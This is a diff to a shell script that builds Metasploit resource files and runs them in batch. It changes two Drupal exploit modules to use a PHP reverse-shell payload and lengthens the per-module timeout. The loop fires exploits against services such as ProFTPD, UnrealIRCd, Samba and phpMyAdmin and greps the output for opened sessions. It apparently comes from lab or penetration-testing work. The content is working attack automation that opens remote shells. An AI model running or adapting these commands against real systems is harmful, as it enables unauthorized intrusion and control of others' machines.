@@ -60,7 +60,7 @@ setg LPORT 4447
 use exploit/unix/webapp/drupal_drupalgeddon2
 set RPORT 80
 set TARGETURI /drupal/
-set PAYLOAD php/meterpreter/reverse_tcp
+set PAYLOAD php/reverse_php
 run
 sleep 30
 sessions -l
@@ -104,7 +104,7 @@ setg LPORT 4449
 use exploit/multi/http/drupal_drupageddon
 set RPORT 80
 set TARGETURI /drupal/
-set PAYLOAD php/meterpreter/reverse_tcp
+set PAYLOAD php/reverse_php
 run
 sleep 30
 sessions -l
@@ -168,7 +168,7 @@ RC
 
 for m in proftpd unreal ssh_login samba_pipename continuum drupal drupageddon phpmyadmin phpcgi drb; do
   echo "=== 2.$m start ==="
-  timeout 240 msfconsole -q -n -r "$D/$m.rc" </dev/null > "$D/$m.log" 2>&1
+  timeout 330 msfconsole -q -n -r "$D/$m.rc" </dev/null > "$D/$m.log" 2>&1
   echo "msf_rc=$? ($m)"
   grep -E "session [0-9]+ opened|Exploit completed|Exploit failed|no session|Auxiliary module|Login Successful|Login Failed|Success: |\[-\]|\[\+\]" "$D/$m.log" | tail -8
   echo "--- $m full log tail"
